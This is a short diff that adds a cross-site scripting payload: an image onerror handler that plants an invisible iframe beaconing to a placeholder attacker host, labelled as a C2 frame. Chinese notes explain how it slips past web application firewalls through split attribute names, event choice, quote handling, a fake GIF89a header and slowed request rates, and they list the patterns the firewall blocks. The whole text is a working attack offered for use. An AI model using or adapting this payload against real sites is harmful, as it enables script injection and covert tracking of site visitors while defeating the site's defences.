@@ -1,0 +1,8 @@
+<img src=x onerror="var f=document.createElement('iframe');f.setAttribute('s'+'rc','https://ATTACKER/beacon');f.setAttribute('i'+'d','__c2frame');f.setAttribute('st'+'yle','position:fixed;width:0;height:0;left:-1000px;border:0');document.body.appendChild(f)">
+
+要点：
+1. 属性名拆成 's'+'rc' / 'i'+'d' / 'st'+'yle' 再交给 setAttribute，WAF 规则匹配不到 src=/id=/style= 字面量。
+2. 事件用 onerror（img src=x 必然触发），避免 onload（常被拦）。
+3. 整段用双引号包裹事件值，内层只用单引号，避免 WAF 的引号/实体变体规则。
+4. 文件头加 GIF89a; 以伪装图片，服务端按 magic 不严格时可直接过。
+5. 若 403，先降速到 ≥3s/请求再试；被拦的写法：<script>、f['s'+'rc']=、atob(、document.title、srcdoc、onload=、ontoggle=。
